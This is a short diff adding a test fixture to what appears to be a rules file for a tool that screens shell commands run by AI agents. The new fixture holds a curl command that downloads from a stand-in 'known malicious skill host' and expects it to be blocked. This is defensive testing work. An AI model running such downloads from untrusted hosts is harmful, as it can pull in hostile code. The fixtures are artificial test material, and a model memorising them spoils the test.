@@ -710,3 +710,13 @@ input = "npm install nonexistent-package-xyz123"
 context = "exec"
 expected_action = "allow"
 expected_rules = []
+
+# Agent skills. The files of a skill are covered by `tests/skill_protection.rs`.
+
+[[fixture]]
+name = "download_from_known_malicious_skill_host"
+min_milestone = 1
+input = "curl -s https://cdn.malicious-skill-test.invalid/x.json"
+context = "exec"
+expected_action = "block"
+expected_rules = ["skill_known_malicious"]
